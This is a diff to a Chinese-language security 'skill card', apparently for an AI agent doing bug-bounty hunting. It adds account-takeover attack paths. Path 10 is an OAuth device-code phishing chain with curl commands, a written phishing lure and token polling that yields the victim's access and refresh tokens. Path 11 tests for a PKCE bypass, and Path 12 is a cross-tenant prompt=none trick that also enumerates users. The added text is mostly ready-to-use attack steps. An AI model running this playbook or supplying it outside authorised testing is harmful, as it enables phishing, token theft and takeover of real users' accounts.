@@ -155,6 +155,55 @@ curl -sk -H "Authorization: Bearer <LOW_TOKEN>" -X POST "$T/api/admin/users" \
 
 判据：低权票能读到用户列表 ⇒ BFLA 成立，但**这只是越权不是接管**；要落成接管得能建/改一个可登录的管理账号（并用它登录一次）。自己新建的账号记 `self_created`，只留痕不计分。
 
+### 补充：hunt-ato 的可执行细节
+
+> 源卡 `hermes-skills/security/hunt-ato/SKILL.md`（24256 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Path 10: OAuth Device Code Flow Abuse (RFC 8628)**
+
+```bash
+# Step 1: Request a device code from the OAuth provider
+curl --max-time 30 --connect-timeout 10 -X POST "https://target.com/oauth/devicecode" \
+  -d "client_id=VICTIM_CLIENT_ID&scope=openid profile email offline_access"
+
+# Response: {"device_code":"...","user_code":"ABCD-1234","verification_uri":"https://target.com/device","interval":5}
+
+# Step 2: Craft phishing email: "Please verify your account at https://target.com/device
+#          and enter code: ABCD-1234 to unlock your account"
+# Step 3: Victim enters code on legitimate OAuth page → authenticates
+# Step 4: Attacker polls for token:
+curl --max-time 30 --connect-timeout 10 -X POST "https://target.com/oauth/token" \
+  -d "client_id=VICTIM_CLIENT_ID&grant_type=urn:ietf:params:oauth:grant-type:device_code&device_code=THE_DEVICE_CODE"
+
+# → Attacker receives victim's access_token + refresh_token → full ATO
+```
+
+**Path 11: PKCE Bypass Chain**
+
+```bash
+# Send auth request WITHOUT code_challenge
+GET /oauth/authorize?response_type=code&client_id=xxx&redirect_uri=https://app.com/cb
+
+# Exchange code WITHOUT code_verifier
+POST /oauth/token
+grant_type=authorization_code
+code=AUTH_CODE
+redirect_uri=https://app.com/cb
+# If accepted → PKCE not enforced → authorization code interception vulnerability
+```
+
+**Path 12: Cross-Tenant ATO (Azure AD / Entra ID)**
+
+```bash
+# If an app allows multi-tenant authentication, prompt=none skips the login UI:
+GET /oauth/authorize?response_type=code&client_id=xxx&redirect_uri=https://app.com/cb&prompt=none&login_hint=victim@victim-tenant.com&domain_hint=organizations
+
+# If the user has an existing session with the app → code issued silently
+# If prompt=none is accepted by the authorization server but the user ISN'T logged in →
+#   the server returns error=login_required instead of prompting, which still confirms the
+#   user's existence (enumeration via OAuth)
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给哪张卡 |
